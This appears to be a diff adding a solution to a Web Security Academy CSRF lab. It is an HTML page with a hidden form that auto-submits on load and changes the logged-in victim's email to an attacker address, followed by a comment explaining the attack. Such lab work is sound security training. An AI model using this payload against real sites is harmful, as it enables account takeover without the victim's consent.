@@ -1,0 +1,14 @@
+<form action="https://0a150037046f307b81e1075f00cb009b.web-security-academy.net/my-account/change-email">
+    <input type="hidden" name="email" value="attacker@web-security-academy.net">
+</form>
+<script>
+    document.forms[0].submit();
+</script>
+
+<!-- This attack is a Cross-Site Request Forgery (CSRF) attack. 
+The attacker creates a form that submits a request to change 
+the email address associated with the user's account on the target website. 
+The form is hidden and automatically submitted using JavaScript when the page loads. 
+If the user is authenticated on the target website, 
+this will cause their email address to be changed to the attacker's email address 
+without their consent. -->
